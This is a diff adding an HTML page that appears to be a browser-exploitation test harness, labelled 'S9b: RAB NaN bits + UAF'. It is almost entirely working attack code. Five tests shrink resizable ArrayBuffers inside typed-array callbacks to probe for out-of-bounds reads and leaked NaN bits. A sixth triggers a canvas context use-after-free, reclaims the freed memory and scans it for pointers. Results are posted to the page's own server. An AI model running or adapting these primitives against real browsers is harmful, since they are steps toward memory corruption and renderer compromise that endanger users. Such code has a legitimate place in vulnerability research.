@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S9</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hex64(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+function hexbuf(u8,off,len){var h="";for(var i=off+len-1;i>=off;i--)h+=("0"+u8[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S9b: RAB NaN bits + UAF ===");
+
+// Test 1: map with resize — dump NaN bits
+L("--- T1: map+resize NaN bits ---");
+try{
+  var rab=new ArrayBuffer(64,{maxByteLength:256});
+  var ta=new Float64Array(rab);
+  for(var i=0;i<8;i++) ta[i]=i*1.1;
+
+  var mapped=ta.map(function(v,idx){
+    if(idx===1) rab.resize(16);
+    return v*2;
+  });
+
+  L("T1: mapped.length="+mapped.length);
+  for(var i=0;i<mapped.length;i++){
+    L("T1: ["+i+"]="+mapped[i]+" bits="+hex64(mapped[i]));
+  }
+
+  // Check if any NaN has non-canonical bits
+  for(var i=2;i<mapped.length;i++){
+    FF[0]=mapped[i];
+    var hi=UU[7]<<8|UU[6];
+    var canonical=(hi===0x7FF8 && UU[5]===0 && UU[4]===0 && UU[3]===0 && UU[2]===0 && UU[1]===0 && UU[0]===0);
+    if(isNaN(mapped[i]) && !canonical){
+      L("T1: ["+i+"] NON-CANONICAL NaN! "+hex64(mapped[i])+" *** LEAK? ***");
+    }
+  }
+  rab.resize(64);
+}catch(e){L("T1: "+e.message);}
+
+// Test 2: Same with Uint32Array — integer OOB reads
+L("--- T2: map+resize Uint32 ---");
+try{
+  var rab2=new ArrayBuffer(64,{maxByteLength:256});
+  var ta2=new Uint32Array(rab2);
+  for(var i=0;i<16;i++) ta2[i]=0xDEAD0000+i;
+
+  var mapped2=ta2.map(function(v,idx){
+    if(idx===1) rab2.resize(8);
+    return v+1;
+  });
+
+  L("T2: mapped.length="+mapped2.length);
+  for(var i=0;i<mapped2.length;i++){
+    L("T2: ["+i+"]=0x"+mapped2[i].toString(16));
+  }
+  rab2.resize(64);
+}catch(e){L("T2: "+e.message);}
+
+// Test 3: forEach + resize — read stale values
+L("--- T3: forEach+resize ---");
+try{
+  var rab3=new ArrayBuffer(64,{maxByteLength:256});
+  var ta3=new Float64Array(rab3);
+  for(var i=0;i<8;i++) ta3[i]=i+100.5;
+  var vals=[];
+
+  ta3.forEach(function(v,idx){
+    if(idx===1) rab3.resize(16);
+    vals.push({idx:idx,val:v,bits:hex64(v)});
+  });
+
+  for(var i=0;i<vals.length;i++){
+    L("T3: ["+vals[i].idx+"]="+vals[i].val+" "+vals[i].bits);
+  }
+  rab3.resize(64);
+}catch(e){L("T3: "+e.message);}
+
+// Test 4: reduce with resize
+L("--- T4: reduce+resize ---");
+try{
+  var rab4=new ArrayBuffer(64,{maxByteLength:256});
+  var ta4=new Float64Array(rab4);
+  for(var i=0;i<8;i++) ta4[i]=i+0.5;
+  var accum=[];
+
+  ta4.reduce(function(acc,v,idx){
+    if(idx===2) rab4.resize(16);
+    accum.push({idx:idx,val:v,bits:hex64(v)});
+    return acc+v;
+  },0);
+
+  for(var i=0;i<accum.length;i++){
+    L("T4: ["+accum[i].idx+"]="+accum[i].val+" "+accum[i].bits);
+  }
+  rab4.resize(64);
+}catch(e){L("T4: "+e.message);}
+
+// Test 5: find/findIndex with resize
+L("--- T5: find+resize ---");
+try{
+  var rab5=new ArrayBuffer(64,{maxByteLength:256});
+  var ta5=new Float64Array(rab5);
+  for(var i=0;i<8;i++) ta5[i]=i+10.5;
+  var seen=[];
+
+  ta5.find(function(v,idx){
+    if(idx===1) rab5.resize(16);
+    seen.push({idx:idx,val:v,bits:hex64(v)});
+    return false; // never find, iterate all
+  });
+
+  for(var i=0;i<seen.length;i++){
+    L("T5: ["+seen[i].idx+"]="+seen[i].val+" "+seen[i].bits);
+  }
+  rab5.resize(64);
+}catch(e){L("T5: "+e.message);}
+
+// Test 6: Canvas UAF + single RAB grow (lightweight)
+L("--- T6: UAF + RAB ---");
+try{
+  var c=document.createElement("canvas");c.width=1;c.height=1;
+  var d=null,o={};
+  Object.defineProperty(o,"alpha",{get:function(){d=c.getContext("2d");return true;}});
+  c.getContext("bitmaprenderer",o);
+  if(!d){L("T6: no UAF");throw new Error("fail");}
+
+  // Single RAB grow to try to reclaim freed ctx2d
+  var rab6=new ArrayBuffer(64,{maxByteLength:2048});
+  rab6.resize(1024);
+  var u6=new Uint8Array(rab6);
+  var f6=new Float64Array(rab6);
+
+  // Write lineWidth through dangling
+  try{d.lineWidth=1337.1337;}catch(e){}
+
+  // Scan RAB for lineWidth
+  var found=false;
+  for(var i=0;i<f6.length;i++){
+    if(f6[i]>1337 && f6[i]<1338){
+      L("T6: lineWidth in RAB at f64["+i+"]! "+f6[i]);
+      // Dump neighborhood
+      var base=i*8;
+      for(var j=Math.max(0,base-16);j<Math.min(u6.length,base+24);j+=8){
+        L("T6: +0x"+j.toString(16)+": "+hexbuf(u6,j,8));
+      }
+      found=true;
+      break;
+    }
+  }
+
+  // Also scan for pointer-like values
+  if(!found){
+    var ptrs=0;
+    for(var i=0;i<u6.length-7;i+=8){
+      if(u6[i+7]===0 && u6[i+6]===0 && u6[i+5]<0x02 && (u6[i+4]!==0||u6[i+3]!==0||u6[i+2]!==0)){
+        var allz=true;
+        for(var k=0;k<6;k++){if(u6[i+k]!==0){allz=false;break;}}
+        if(!allz){
+          ptrs++;
+          if(ptrs<=3) L("T6: ptr? +0x"+i.toString(16)+": "+hexbuf(u6,i,8));
+        }
+      }
+    }
+    L("T6: lineWidth not found, ptrs="+ptrs);
+  }
+}catch(e){L("T6: "+e.message);}
+
+S("done");
+L("=== S9b DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s9b"}');}catch(e){}
+}
+</script>
+</body>
+</html>
